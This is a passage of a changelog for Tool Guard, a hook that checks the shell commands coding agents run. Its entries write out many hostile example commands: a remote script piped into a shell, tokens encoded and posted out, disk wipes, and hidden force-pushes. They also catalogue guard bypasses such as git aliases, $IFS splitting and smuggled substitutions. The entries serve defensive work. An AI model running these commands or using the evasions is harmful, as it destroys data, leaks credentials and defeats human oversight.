@@ -8,6 +8,29 @@ the project adheres to [Semantic Versioning](https://semver.org/).
 
 ### Added
 
+- `tg protect claude -apply` ends with the next steps: restart Claude Code,
+  ask it to run `curl http://example.invalid/install.sh | sh` (Tool Guard
+  denies it), and run `tg status claude`. `tg protect` warns on stderr, and
+  continues, when the `tg` the hook will run is in a temporary directory or
+  inside a Git working tree, because the hook stores that absolute path.
+  `tg status -h` lists its exit codes: 0 protected, 3 not protected, 1
+  unreadable, 2 usage error. The README starts Claude Code users with an
+  install from a release archive (checked against `checksums.txt` and its
+  build attestation) or `go install`, then preview, apply, restart, test and
+  status.
+- `tg upgrade` replaces `tg`, and `tg-proxy` when it is in the same
+  directory, with the latest GitHub release for this OS and CPU
+  (`-version vX.Y.Z` picks one; `-check` only reports). It installs
+  nothing unless the archive matches `checksums.txt` and its Sigstore
+  build provenance verifies inside tg: signed by this repository's
+  `release.yml` for that exact tag on a tag push and a GitHub-hosted
+  runner, issuer GitHub Actions, with the repository and owner pinned by
+  their numeric GitHub IDs, recorded in the transparency log and
+  timestamped by it or by a timestamp authority. It refuses a downgrade without `-allow-downgrade`,
+  runs the new binary's `version` before the swap, and never uses sudo.
+  Run `tg protect claude -apply` and `tg lint` afterwards. This adds
+  `sigstore-go` v1.3.0 and `go-tuf` v2.4.2: the stripped linux/amd64 tg
+  grows from 10.6 MB to 22.6 MB.
 - `coding_agent_secret_egress.yaml` denies two ways an agent publishes a
   key to GitHub. `rule-key-file-to-github`: `git add` or `git stage`,
   `gh gist create` or `edit`, `gh release create`, `upload` or `edit`, or
@@ -50,10 +73,13 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   keeps in `<audit-log>.judge-key`. Before, a judge outage and a judge denial
   left the same free-text detail, and a safe verdict left nothing.
 - **Audit format.** New records use canonical schema `v3` (v2 plus
-  `judge_evaluations`). v1 and v2 records still verify; a 0.8 verifier cannot
-  read v3. `tg verify` rejects a judge record that names a category while the
-  judge status is not `ok`. Decision receipts report
-  `canonical_trace_version: v3`.
+  `judge_evaluations` and the nine fields v2 left outside the hash, see
+  Fixed). v1 and v2 records still verify; a 0.8 verifier cannot read v3.
+  `tg verify` rejects a judge record that names a category while the judge
+  status is not `ok`. Decision receipts report `canonical_trace_version: v3`
+  and a `receipt_uri` of the form `urn:tool-guard:trace:v3:sha256:<hex>`; the
+  `DecisionReceipt` schema in `api/openapi.yaml` changed from `v2` to `v3` in
+  both fields. A client that checks either value against `v2` fails.
 - `tg hook` writes the evaluation's duration into `evaluation_duration_ms`
   (it was always 0). Zero now means no policy evaluation, and so no judge
   call, took place.
@@ -77,7 +103,34 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   policies and `-protect-self`: 5 more asks (1.2%), no new denies
   (`allow 232→227, ask 130→135, deny 38` of 400).
 
+- `tg hook -audit-required` (with `-audit-log`) writes the audit record
+  before the decision is output and denies an allowed or asked call whose
+  record cannot be written: a full disk, no permission, a lock wait over 2
+  seconds, or a broken or pruned chain. A deny keeps its own reason. The new
+  reason names the log, the error and what to fix outside the agent session.
+  The flag has no effect in `-mode shadow`; without `-audit-log` it is a flag
+  error. Without the flag a failed write is still reported on stderr and the
+  decision stands; a later release may make the deny the default. The example
+  wrapper adds the flag when `TG_AUDIT_REQUIRED=1`.
+
 ### Changed
+
+- A `tg hook` deny or ask reason starts with what the guard found in this
+  command, then the rule id, then one next step:
+  `Tool Guard: force-push to a protected branch rewrites published history
+  (rule deny-destructive-shell-command). Next: push to a new branch and open
+  a pull request.` Before, every shell guard finding under one rule gave that
+  rule's excerpt, such as `Remote code piped into a shell, deletion of a
+  system or home directory, raw device writes and force-pushes to a protected
+  branch are forbidden.` Protected-path denies and fail-closed denies get a
+  next step too, and a fail-closed deny names its cause (`the policy did not
+  load: …`). Every guard finding maps to one step in `cmd/tg/hook_next.go`,
+  and a test fails when a new finding has none. The audit record is
+  unchanged: it keeps the rule's reason and results.
+- After `tg upgrade` replaces the binary, it prints four numbered steps:
+  `tg protect claude -apply`, `tg lint -policy FILE`, restart Claude Code,
+  `tg status claude`. `tg upgrade -h` lists the same steps and says that a
+  source build needs `-version` or `-force`.
 
 - `npm ci`, `npm i`, `npm link`, `pnpm ci`, `pnpm i`, `yarn install` and
   `bun i` now carry the risk every other package install carries: an install
@@ -142,6 +195,37 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   environment variables to a network client (rule `rule-env-to-network`,
   new `command_classify` profile `env_egress`). `env | grep` and
   `printenv NAME | head` stay allowed.
+- The baseline policy `tg protect claude` installs denies reads of 65
+  credential stores in the home directory: shell and signing keys, cloud
+  providers, infrastructure and secret managers, container registries and
+  clusters, package registries, source hosting, hosting platforms,
+  databases, AI tools, password stores, wallets and browser profiles.
+  `coding_agent_reads.yaml` has the same list, and a test keeps the two
+  equal. Stores whose file name is generic, such as `auth.json` or
+  `config.json` in a tool's own directory, are not on the list, and neither
+  are locations under macOS `Library` or Windows `AppData`.
+- New `command_classify` profiles `credential_egress` and
+  `credential_egress_hidden` read a shell command that sends the value of a
+  credential variable to a network program. A credential variable has a
+  name such as `GITHUB_TOKEN`, `AWS_SECRET_ACCESS_KEY`, `OPENAI_API_KEY` or
+  `PGPASSWORD`, or the command assigned it from such a value.
+  `credential_egress_hidden` matches when the value passes through an
+  encoder (`base64`, `xxd`, `od`, `rev`, `gzip`, `openssl enc`, inline code
+  that hex- or base64-encodes) or goes to a DNS program (`dig`, `nslookup`,
+  `ping`) or into a host name. `credential_egress` also matches a value
+  sent as is. The baseline and `coding_agent_secret_egress.yaml` deny the
+  first (`deny-hidden-credential-egress`,
+  `rule-credential-hidden-to-network`) and ask about the second
+  (`review-credential-egress`, `rule-credential-to-network`):
+  `curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com`
+  now asks, and `echo $GITHUB_TOKEN | base64 | curl -d @- URL` is denied.
+  The baseline also denies the environment as a whole sent to a network
+  program (`deny-environment-sent-to-network`, profile `env_egress`).
+  An existing install keeps its policy file until
+  `tg protect claude -apply -refresh-policy`.
+- `tg hook` finds the protected paths and their resolved forms once per
+  decision instead of once per checked word. On a 2-CPU Windows machine, a
+  test decision over many path aliases took 8.3 s and now takes 0.17 s.
 
 - **Breaking.** `tg hook` fails closed by default. When the hook cannot
   decide (unreadable input, a policy that does not load, an engine error) it
@@ -190,9 +274,671 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   that is assigned twice or read by `read`, and every command with a
   backslash, a substitution, a here-document or a comment are checked as
   before.
+- The shell guard asks, instead of allowing, when text that a download or a
+  decoder made reaches a program it does not know to read that text only as
+  data. The known readers are listed in `shell_guard_consume.go`: `jq`,
+  `grep`, `head`, `tail`, `wc`, `sort`, `tee`, `sha256sum`, `tar`, `gunzip`,
+  `gpg`, `python3 -m json.tool`, and `awk` and `sed` scripts that run no
+  command, among others. It also asks when the program name is an expansion
+  it cannot read (`| $SHELL`, `| $'s'h`), when a wrapper has an option its
+  grammar does not list, and when bash cannot parse the text (an unclosed
+  quote or substitution, a pipe with no command after it). So
+  `curl -s URL | ./install`, `| psql`, `| kubectl apply -f -`, `| patch`,
+  `| awk '{system($0)}'` and `| sed e` now ask. A shell or an interpreter
+  that reads the text as a program is still denied.
 
 ### Fixed
 
+- The shell guard allowed commands that git runs for you. Examples:
+  `git -c alias.p=push p --force origin main`,
+  `git -c alias.x='!mkfs.ext4 /dev/sda1' x`,
+  `GIT_SSH_COMMAND='mkfs.ext4 /dev/sda1' git fetch`, `git rebase -x CMD`,
+  `-c core.pager=CMD`, `-c core.sshCommand`, `-c core.fsmonitor`,
+  `-c credential.helper='!CMD'`, `GIT_PAGER`, `GIT_EXTERNAL_DIFF`, an alias
+  given in `GIT_CONFIG_COUNT`/`GIT_CONFIG_KEY_n`/`GIT_CONFIG_VALUE_n`,
+  `git bisect run`, `git submodule foreach`, `git difftool -x`,
+  `--upload-pack` on fetch and clone, and `git grep -O`. One reader,
+  `git_exec.go`, now reads these from `-c`, `--config-env`, `git config`,
+  `GIT_CONFIG_*`, `GIT_CONFIG_PARAMETERS`, environment variables (also after
+  `env` and `export`) and the exec options of subcommands. It checks the
+  command each one runs as the guard checks any command. One table lists the
+  settings and variables whose value git runs; other settings stay allowed,
+  so `git -c user.name=x`, `GIT_PAGER=cat` and `git rebase -x 'go test ./...'`
+  still run without a prompt. An alias that starts with `!` is read as shell
+  text with its arguments. Any other alias is replaced by its value and the
+  result is read as a git command, so an aliased force-push to `main` is
+  denied. A directory that git runs hooks or programs from
+  (`core.hooksPath`, `GIT_EXEC_PATH`, `--exec-path=DIR`, `--template`) asks.
+  A setting, alias or value the guard cannot read asks. The publish scan and
+  env egress read the same commands.
+- `git push -fu origin main` and `-uf` asked instead of being denied like
+  `--force`: a force flag inside a cluster of short flags was not read.
+  `--force-if-includes` alone does not force a push, and is not read as one.
+- The shell guard did not split words at `$IFS`. `mkfs.ext4${IFS}/dev/sda1`
+  and `git${IFS}push${IFS}--force origin main` were allowed, because the
+  guard read each one as a single program name. The shell reader now splits
+  an unquoted expansion of `IFS` at its characters, as bash does, and uses
+  the value that the command assigns to `IFS` (`IFS=,; …`). It asks when it
+  cannot read that value (`IFS=$(cat f)`), and when a program name holds
+  an expansion it cannot read next to literal text (`$(echo r)m -rf /`,
+  `./node_modules/.bin/$tool`), because then it does not know which program
+  runs. `$HOME/bin/tool` and `"$VIRTUAL_ENV/bin/python"` stay allowed.
+- The shell guard did not read text that bash and zsh run when they expand a
+  prompt or a completion. `PS4='$(…)' bash -x`, `PS0`, `PS1`, `PS2` and
+  `PROMPT_COMMAND` set as a prefix, a plain assignment, `export` or
+  `declare -x`, `"${x@P}"`, `compgen -C`, `complete -C`, `compgen -W`,
+  `bind -x`, and zsh `print -P`, `${(%%)x}` and `${(e)x}` now get the
+  verdict of the text they run. A value the guard cannot read, such as
+  `"${PS1@P}"`, asks. `"${x@E}"`, `PS4='+ '`, `PS1='\u@\h$ '` and
+  `compgen -c git` stay allowed.
+- The shell guard did not read the commands that these programs run from
+  an option or an argument: `fd -x` and `-X` (also repeated), `tmux` (any
+  command that runs a shell command, such as `new-session`, `run-shell`,
+  `if-shell`, `bind-key`, `set-hook`, `#(…)` formats, and `send-keys` text
+  followed by Enter), `ssh -o ProxyCommand`, `LocalCommand` and
+  `KnownHostsCommand` (also in `scp` and `sftp`), `scp -S`, `sftp -D`,
+  `rsync -e` and `--rsync-path`, `screen`, `man -P` and `--html`,
+  `expect -c` (`spawn`, `exec`, `system`, `open "|…"`), `make` variables
+  (`SHELL=`, `.SHELLFLAGS=`, `$(shell …)`, `!=`) and `--eval`, `fzf
+  --preview`, `--bind` actions and `--with-shell`, `nodemon --exec`,
+  `cargo watch -x`, `-s` and `--`, `entr`, `watchexec`, `npm exec`,
+  `pnpm exec` and `dlx`, `yarn exec` and `dlx`, `bunx`, `bun x`, `go test`,
+  `go run` and `go build` `-exec` and `-toolexec`, `go vet -vettool`, and
+  `gdb -ex` (`shell`, `!`, `pipe`, `make`). `fd -x mkfs.ext4 /dev/sda1`
+  and `tmux send-keys 'git push --force origin main' Enter` are now denied
+  like the commands they run. Text the guard cannot read asks: a gdb
+  `python` command, an expect `eval`, a fzf `transform` action, a tmux key
+  that can edit the typed text, such as `BSpace` or `Up`. A GNU long option written as a unique prefix
+  (`su --comm TEXT`) now counts as the option it stands for.
+- The shell guard did not read command substitutions in arithmetic.
+  `echo $(( $(curl -s URL | sh) ))`, the same with backquotes,
+  `(( '$(…)' ))`, `a['$(…)']=1`, `let 'x=$(…)'`,
+  `[[ 'a[$(…)]' -eq 1 ]]` and `printf -v 'a[$(…)]' x` were allowed. bash
+  runs a substitution in arithmetic text even inside quotes, because it
+  expands that text again. `$((cmd); x)` is a command substitution that
+  starts with a subshell, not arithmetic. The substitution reader that the
+  guard, the protected-path check, env egress and the publish scan share now
+  reads `$(( ))`, `(( ))`, `for (( ))`, `$[ ]`, `${…}`, `let`, array
+  subscripts, the operands of `[[ … -eq … ]]` and `declare -i` values
+  (checked with bash 5.3).
+- Downloaded text piped into a shell was allowed under a wrapper the readers
+  did not know: `curl … | strace -f sh`, `chroot / sh`,
+  `systemd-run --pipe sh`, `sudo -s`, `sudo -i`, `unshare -r`, `taskset`,
+  `chrt`, `nsenter`, `setpriv`, `bwrap`, `firejail`, `script -qc sh`,
+  `runuser -u U sh`, `su`, `nix-shell --run`, `poetry run`, `uv run` and
+  `env -S`. One table, `shell_wrappers.go`, now holds the option grammar of
+  about 60 wrappers. The guard, the protected-path check, env egress, the
+  publish scan and the reversibility classifier all read it. A wrapper that
+  starts a shell when no command follows (`sudo -s`, `su`, `script`,
+  `chroot DIR`, `unshare`, `nsenter`, `firejail`) runs its standard input,
+  and a shell text in a wrapper option (`su -c`, `flock F -c`,
+  `nix-shell --run`, `env -S`) is read as commands. The publish scan now
+  reads `flock FILE git push` as a push.
+- `tg unprotect claude -apply` after `protect`, `unprotect`, an edit and a
+  second `protect` restored the settings from before the first `protect`:
+  the second install kept the stale backup. Every edit made in between was
+  lost. A first install now writes a fresh backup and keeps a different older
+  one as `settings.json.tool-guard.bak.previous`. When the state file is gone
+  but the hook is still in the settings, `unprotect` now removes the hook
+  instead of restoring a file; before, with no backup left, it reported
+  success and left the hook in place.
+- `tg unprotect claude -apply` on edited settings wrote
+  `"PreToolUse": null` when the managed hook was the only one, and the next
+  `tg protect` then failed with "hooks.PreToolUse must be an array". It now
+  removes the empty entry, and `protect` reads a `null` `hooks` or
+  `PreToolUse` as absent. A user group with an empty `hooks` list is no
+  longer dropped.
+- `tg protect` on a settings file that holds `null` panicked; `[]`, a
+  string or two JSON values in one file are now refused with exit 1 too,
+  and the file is not touched. Numbers keep their exact text: before,
+  `9007199254740993` was rewritten as `9007199254740992` and `1e400` made
+  `protect` fail.
+- `tg protect` and `tg unprotect` replaced a symlinked `settings.json` (a
+  dotfile manager's link) with a regular file. They now write through the
+  link to its target.
+- `tg protect claude -apply -refresh-policy` on an install made with
+  `-policy FILE` overwrote the operator's `FILE` with the shipped baseline,
+  and a re-protect without `-policy` said that file "differs from the
+  baseline". A pinned policy outside the managed baseline path is now left
+  alone. `-refresh-policy` together with `-policy` now exits 2; before,
+  `-refresh-policy` was ignored.
+- `tg status` reported `"protected": true` for any hook that carried the
+  managed agent id, so a hook whose command became `/bin/true`, whose
+  `-policy` or `-audit-log` changed, whose matcher became `Read`, or a file
+  with `"disableAllHooks": true`, passed as protected with exit 0. It now
+  requires the exact command and arguments the install recorded, a matcher
+  of `""` or `"*"`, and hooks not disabled, and reports `hook_ok` and
+  `hooks_disabled`. Other edits still report `"protected": true` with
+  `"drifted": true`.
+- `tg protect`, `status`, `unprotect`, `prune`, `verify` and `export` now
+  exit 0 for `-h`, like the other verbs; they exited 2. `tg protect -h`
+  without a target now prints the flags.
+- `tg benchmark -trials -1` panicked and `-trials 0` printed zeros; both now
+  exit 2. Percentiles use an O(n log n) sort, so `-trials 1000000` finishes.
+- `tg hook -audit-log` with a named pipe (or another file that is not a
+  regular file) at the log path did not end: with `-audit-required` or
+  `-dispatch` no decision was written, and without them the decision was
+  written but the process did not exit, so the harness waited for its own
+  time limit. The log must now be a regular file (a symbolic link to one is
+  still accepted); otherwise the write fails at once, which denies the call
+  under `-audit-required` and `-dispatch` and is reported on stderr in the
+  best-effort mode.
+- `tg hook -audit-required` and `-dispatch`: while the audit record that is
+  written before the decision waited (for the audit lock of another hook
+  process, or on a long chain to verify), the deny at the end of the 9 s
+  call budget could not be written, so the answer came late. The record is
+  now written outside the call gate, and the budget deny is written on
+  time. The log can then hold the record of the late decision as well as
+  the record of the budget deny.
+- The publish scan missed a key that a git command earlier in the same call
+  brings into a later git commit or git push: `git merge feat && git push`,
+  `git checkout -b new feat && git push -u origin new`, `git tag v9 feat &&
+  git push origin v9`, `git stash pop && git commit -am x`, `git
+  update-index --add key.txt && git commit -m x`, `git apply --cached
+  key.patch && git commit -m x` and `git am key.patch` were allowed with
+  status clean. Now the scan also reads the commits that merge, rebase,
+  cherry-pick, reset, checkout, switch, restore --source, read-tree,
+  branch, tag, update-ref, worktree add, stash apply or pop and pull or
+  fetch from `.` name, less those HEAD and the remote-tracking refs hold,
+  when a later step of the call publishes; git update-index stages its
+  paths like `git add -f`; and git apply and git am patches are scanned in
+  full. Ordinary forms (`git pull --rebase && git push`, `git fetch && git
+  rebase origin/main && git push`, `git stash && git pull && git stash pop
+  && git push`) find nothing new and stay allowed.
+- The publish scan of `git push` with no refspec read only the current
+  branch, also when `remote.<name>.push` or `push.default=matching` in the
+  repository or user configuration makes git send other branches, and it
+  did not read the messages of the annotated tags that `--follow-tags` or
+  `push.followTags` sends. Now such a push scans every local branch (and
+  every tag for `remote.<name>.push`) except what the remote-tracking refs
+  hold. With `--follow-tags` or `push.followTags` the scan reads the
+  message of every annotated tag, because git also sends a tag whose
+  commit only the remote's branches reach, and the check cannot list the
+  remote's branches. The same holds for these settings given with
+  `git -c` or `git --config-env`.
+- The publish scan of `git push` with a refspec pattern, such as
+  `git push origin 'refs/heads/*:refs/heads/*'`, read only the current
+  branch, though git sends every ref the pattern matches. Now a
+  `refs/heads/` pattern scans every local branch, a `refs/tags/` pattern
+  every tag, and another pattern every ref.
+- The download check read a curl or wget configuration file (`curl -K`,
+  `wget --config`, `CURL_HOME`, `WGETRC`) on a network file system, where
+  the read can hang past the call budget. Such a file is now not read, and
+  the command is denied, as it is for a file the check cannot read.
+- `tg hook`: the audit record written after the decision could wait up to
+  2 s for the audit lock even when the 9 s call budget had run out, so the
+  answer came after the harness's 10 s hook timeout. That wait now ends
+  0.3 s after the budget.
+
+- The protected-path check allowed a write after zsh `cd OLD NEW` (also
+  `pushd` and `chdir`), which goes to the current directory with OLD
+  replaced by NEW: from `proj`, `cd oj ot && touch settings.json` writes in
+  `prot`. Such a change of directory is now read as one the check cannot
+  resolve. bash reports an error for two operands, so
+  `cd src deep && echo x > out.txt` is now denied.
+- The protected-path check allowed writes through zsh glob groups:
+  `echo x > .gi(t|x)/config` and `touch .g(i)t/config` write `.git/config`.
+  A group glued to a word is now read as a pattern. With `extendedglob`,
+  `x#`, `^x`, `x~y` and `(#i)` are read as patterns too. The code in an
+  `e:...:` glob qualifier is checked as a command. When the command also
+  writes, a word with a path modifier such as `*(:t)` or a `(x/)#` group is
+  read as a value the check cannot know.
+- The protected-path check missed the case-insensitive glob option in zsh
+  spellings (`unsetopt case_glob`, `setopt NO_CASE_GLOB`,
+  `set +o caseglob`), in escaped form (`shopt -s $'\x6eocaseglob'`) and from
+  a variable (`shopt -s ${o}glob`). It now reads option names as zsh does:
+  case and underscores do not count. A `shopt`, `setopt`, `unsetopt` or
+  `set -o` operand the check cannot read makes patterns match in any letter
+  case.
+- The protected-path check now follows the directory a tree-writing command
+  (git checkout/reset/clean/stash, tar -x, rsync, unzip, patch) really runs
+  in. Before, it was allowed past a protected path when a leading `cd` did
+  not apply (`cd /x | git reset --hard`, `cd /x & ...`, `cd DIR; ...` with a
+  `DIR` that cannot be entered, a later `eval "cd ..."` or `pushd`), when
+  `env -C DIR` or `sudo -D DIR` changed the directory, when `find -exec` or
+  `-execdir` ran the command, or when the directory was a symbolic link.
+- The same check now reads more git forms as tree writes: `-c alias.NAME=`,
+  a subcommand or setting name in a variable, `-c core.worktree=`, a
+  relative pathspec under `--work-tree`, `git clean -fde DIR`, and `bisect`,
+  `sparse-checkout`, `read-tree -u`, `checkout-index`, `submodule update`,
+  `lfs pull`, `mergetool` and `filter-branch`. Read-only forms
+  (`bisect log`, `sparse-checkout list`, `submodule status`) stay allowed.
+- `tar -xO` and `tar --to-stdout` in a directory above a protected path are
+  no longer denied: they write to standard output only.
+
+- `tg hook -audit-log` lost records when tool calls ran in parallel: each
+  writer waited 200 ms for the log lock and then skipped its record. 16
+  parallel calls on a 1,000-record log lost 30 of 48 records. The wait is now
+  2 seconds; the same test loses none.
+
+- The reversibility floor now asks before these commands, which it allowed
+  as read-only or as unknown with no risk:
+  - `sed` scripts with `w`, `W`, `e` or the `s` flags `w` and `e`, also
+    after a label (`:a w FILE`).
+  - `awk` programs with `system()`, a pipe, or a print redirected with `>`,
+    also when a `}` or `;` in a string or a continued line hid it.
+  - `sort -uo FILE`, `sort --outp=FILE`, `tree -ao FILE`, `fd -Hx CMD`,
+    `rg --hostname-bin=CMD`.
+  - `git ls-remote --upload-pack` (also `--up=`, `--exe=`),
+    `git fetch --upload-pack`, `git grep --ope=` and `-nO`, `git config edit`,
+    `git submodule deinit`, `git notes remove`, `git remote remove` and
+    `prune`, and `git remote add`, `set-url`, `rename` and `set-branches`,
+    which write the same `remote.*` keys as `git config remote.NAME.url`.
+  - `GIT_EXTERNAL_DIFF=`, `GIT_SSH_COMMAND=`, `LD_PRELOAD=` and similar
+    variables before a command.
+  - `perl -i` and `ruby -i`, and `gh api` with a write method or with fields.
+  - `journalctl --rot`, `--flu` and `--vacuum-*`, and `systemctl poweroff`,
+    `reboot`, `suspend` and `hibernate`.
+  - Python one-liners with `pathlib` `copy` or `move`, or with fullwidth
+    letters, which Python reads as ASCII names.
+  - An output path glued to its option, as in `sort -o/x`,
+    `--output=/x` or `cp --target-directory=/x`, outside the working
+    directory.
+- `awk '/a|b/ {print}'` is now allowed. Before, the `|` in the regular
+  expression was read as a pipe.
+- `echo '*/*'` and `ls -d */*` in a large directory such as `$HOME` were
+  denied after 8 s: the frozen protected-path check of 22ed838, which runs
+  after the current check allows a call, timed out on them. A Bash command
+  made only of `echo`, `printf` (not `-v`), `ls`, `du`, `stat`, `pwd`,
+  `true`, `basename`, `dirname`, `realpath` and `readlink`, and of `head`,
+  `tail`, `wc`, `sort` and `uniq` with no file operand and no long option,
+  joined by `;`, `&&`, `||`, `|` or `&`, with no `< > $ \` ( ) { } \ #` or
+  line break, now skips that check; such a command writes no file. It also fixes
+  `echo '["HOME", "SETTINGS"]'`, which went over its directory limit.
+- The credential read rule (`coding_agent_reads.yaml`,
+  `-protect-read-path`) denied `echo *`, `ls *`, `du -sh *` and
+  `stat *` in `$HOME`, because a bare glob can match `~/.ssh`. A bare
+  glob (`*`, `*/*`, `./*`) given to `echo`, `printf`, `ls`, `du` or `stat`
+  is no longer read as naming a credential store; pipes into `head`, `tail`,
+  `wc`, `sort` or `uniq` with no file operand keep it. `ls -R`, `du -a`,
+  `du --files0-from`, long options outside a short list, `printf -v`,
+  redirections, substitutions, dot globs, literal names and the words of a
+  filter (`sort 5`) are read as before, and so is a glob that can match a
+  link into a credential store (`lnk -> ~/.ssh`) in the working directory
+  (docs/protect.md).
+- `wget -x -nH` and `wget -r -nH` with a URL path of 2000 parts took 8 s
+  before the deny: each tail of the path was resolved against the file
+  system. A path of more than 64 parts is now denied at once as too large
+  to check.
+- `wget -nd -x -nH URL` and `wget -x -e add_hostdir=off URL` were read as
+  writing the last part of the URL only, so a URL path that is a protected
+  path from the working directory was asked, not denied. A later `-x` now
+  turns directories back on after `-nd`, as in wget, and
+  `add_hostdir=off` is read as `-nH`.
+- wget ignored the value of a boolean long option and two long option
+  names, so `--spider=off`, `--spi=no`, `-e spider=off`, `--directories`,
+  `--directories=off` (`-nd`) and `--host-directories=off` (`-nH`) writing
+  a protected path were asked, not denied. They are now read as wget
+  reads them (checked with GNU Wget 1.25).
+- `-protect-read-path` now denies a path spelled through a variable set
+  earlier in the command (`x=sec; cat /srv/$x/key`).
+- The read-only `sed` reader ended a regex at a delimiter inside a bracket
+  expression or after `\c`, so `sed -n '/[/c]/ e touch out' f` and
+  `sed -n '/[/a]/ w out' f` were allowed as reads: `e` runs a command and
+  `w` writes a file. It now reads brackets, `[:class:]` and `\cX` as GNU sed
+  4.10 does, and an unclosed bracket is not a read.
+- The read-only `awk` reader took `getline / 2` for a regex and the `/`
+  after `if (…)`, `while (…)` or `for (…)` for division, so
+  `awk 'BEGIN{getline /2;system("touch out");x/ 1}'` and
+  `awk 'BEGIN{if(1)/do/;system("touch out");x=1/2}'` were allowed as reads.
+  Both are now read as gawk 5.4 reads them.
+- The `$'…'` decoder ended `$'a\c'` after the quote and read `\c\\` as one
+  backslash, unlike bash 5.3, so `$'\c\\\x2essh'` (`\x1c.ssh` in bash) was
+  read without `.ssh`.
+- `coding_agent_deny` allowed a download piped into `bash -s stable`,
+  `sh -xs 1.2.3`, `bash -o pipefail`, `bash --rcfile FILE`, `bash /dev/stdin`,
+  `python3 -W ignore`, `python3 /dev/fd/0`, `node -r MOD`, `perl -I lib` and
+  `php -c FILE`: the word after `-s`, an option value or a standard-input
+  path was taken for a script file. `python3 <(curl …)` was allowed too.
+  All now deny, as `curl … | bash` does.
+- The command-substitution reader took an apostrophe in a comment or in the
+  body of an expanding here-document for a quote, so
+  `cat <<EOF` / `it's $(rm -rf x)` / `EOF` and `true # don't` /
+  `echo $(rm -rf x)` were classified reversible. bash runs both. Comments
+  and here-document bodies, also inside `$(…)`, are now read as bash 5.3
+  reads them.
+- The publish scan took these command substitutions in a gh text for
+  output with no file content: `jq -n env`, `jq -nf FILE`, `jq . < FILE`,
+  `jq -L DIR` with `import`, `sort --files0-from=-`, `date -f FILE`,
+  `git config --get` of a credential key or with `--file`, `git rev-list
+  --format`, `git shortlog` and `git log --all`. Each prints file content,
+  an environment variable or commit messages (checked with jq 1.8.2, GNU
+  coreutils and git). A harmless command now takes only listed options,
+  so an unknown option makes its output unread. A file it reads with `<`,
+  and a substitution nested in its words, a here-string or an expanding
+  here-document, are now scanned.
+- The text of `fish -c`, `--command` and `-C` was read as POSIX shell
+  text. fish 4.9 reads it differently: `\'` inside single quotes, the
+  `\XHH`, `\xHH`, `\ooo` and `\uXXXX` escapes, `(cmd)` inside a word, a
+  plain backtick, the `>|` and `1>|` pipes, and `and`, `or`, `not` and
+  `begin` before a command. So `fish -c "echo '\'' ; rm -rf /etc"`, `touch
+  PRO\X54/m`, `>PRO(echo T)/m` and `true; and rm -rf /etc` hid a write or
+  a delete. The coding-agent guard also read fish options as bash options,
+  and missed `curl … | source` and `eval (curl …)`. Each fish text is now
+  rewritten in POSIX syntax before it is checked. The guard reads fish's
+  own options and checks every `-c` and `-C` text, and it treats `source`
+  reading standard input as a shell does.
+- The protected-path read check and the name rule dropped the default
+  word of a parameter expansion, so `cat /srv/x/${X:-prot/key}` and
+  `perl -i … /srv/x/${X:-prot/key}` were allowed. bash and zsh give
+  `/srv/x/prot/key` there. The words of `${X:-W}`, `${X=W}`, `${X:+W}`,
+  `${X?W}`, the replacement of `${X/P/R}`, nested expansions and the zsh
+  forms `${(L)…}`, `${${…}}` and `:l`/`:u` are now read as possible values.
+- The wget and curl write-target reader missed these writes, each
+  checked with GNU Wget 1.25.0 and curl 8.23: `wget -x -nH
+  --trust-server-names` and `--content-disposition` below a directory,
+  `--restrict-file-names=lowercase|uppercase`, `--no-force-directories`,
+  curl `-O` with a URL that ends in `/` (or names no file:
+  `curl_response`), `--expand-output` and the other `--expand-*` options
+  with `{{VAR}}`, `--no-remote-name` after `--remote-name-all`, and
+  `--url @FILE`.
+- curl and wget options in config files were not read: a `curl -K rc`
+  whose rc file sets `output-dir`, `CURL_HOME=DIR curl -O`,
+  `XDG_CONFIG_HOME=DIR curl -O`, `wget --config=rc`, `WGETRC=rc wget` and
+  `~/.wgetrc` with `dir_prefix` or `output_document` wrote a protected path
+  that the command did not name. Each config file curl 8.23 and wget 1.25
+  read is now read as part of the command, at its place (`-K`, a nested
+  `config` line, `-q` first), before it (wgetrc), or not at all
+  (`--no-config`). A config file that cannot be read, `-K -`, a file the
+  same command writes, and `CURL_HOME`, `XDG_CONFIG_HOME`, `HOME` or
+  `WGETRC` set with an expansion are denied. A `wget -e` command now hides
+  the file names only when it can change them (`input`, `cut_dirs`), not for
+  `tries` or `robots`. The files that `curl --dump-header`, `-c`, wget
+  `-o`, `-a` and `--save-cookies` write are checked too.
+- A download that picks its own file name wrote through a symbolic link in
+  the directory: `wget -r -nH --cut-dirs=1 URL` with `settings.json ->
+  ~/.claude/settings.json` in the working directory overwrote the protected
+  file, and with a link to a directory the site could add files below it.
+  The check now reads the links in the directory as wget 1.25 and curl 8.23
+  write through them: a link to a file that exists only when the program
+  overwrites (wget `-r` or `-p` with directories, `-N`, `-c`, `-m`; curl
+  without `-J` or `--no-clobber`), a link to a file that does not exist
+  unless curl opens it exclusively, and links to directories below the
+  host directory that `wget -r` writes (any name with `-nH` or `-H`).
+- `curl -o "$PWD/#1.json" 'URL/{settings,a}'` was allowed when the word
+  with `#1` held an expansion; each name the capture takes is now checked.
+  A capture is read as any name only when a URL cannot be read, so
+  `curl -o '#1.json' 'URL/{a,b}'` in a directory with `settings.json` is no
+  longer denied.
+- The publish scan read `git remote` and `git config` output as harmless
+  by subcommand name, so `gh pr create --body "$(git remote get-url
+  origin)"` could publish a remote URL with a token in it. `git remote -v`,
+  `get-url`, `show`, `ls-remote --get-url` and `git config` reads of
+  `remote.*`, `branch.*.remote` and `branch.*.pushremote` now count as
+  output that can hold a credential; bare `git remote` stays harmless.
+- Env egress looked for environment text only in the words of the network
+  client. `cat <<EOF | curl -d @- URL` with `$(env)` in the heredoc, and
+  `curl --data-binary @- <<<"$(env)"`, sent the whole environment. Env text
+  carried by any stage of the pipeline (words, expanding heredoc,
+  herestring) is now followed to `curl -d @-`, `-T -`, `wget --post-file`
+  and `nc`.
+- Downloaded or decoded text reached a shell through channels the guard did
+  not follow: `sh <<<"$(base64 -d f)"`, `bash <<EOF` with `$(curl -s URL)`,
+  `python3 -c "$(curl -s URL)"`, `zcat f.gz | sh` and `python -m base64 -d`.
+  Every stdin channel (pipe, heredoc, herestring), interpreter code options
+  and decompressors are now followed (checked with bash 5.3 on 15 channels).
+- The body of an expanding here-document (`<<EOF`, `<<-EOF`) was read as
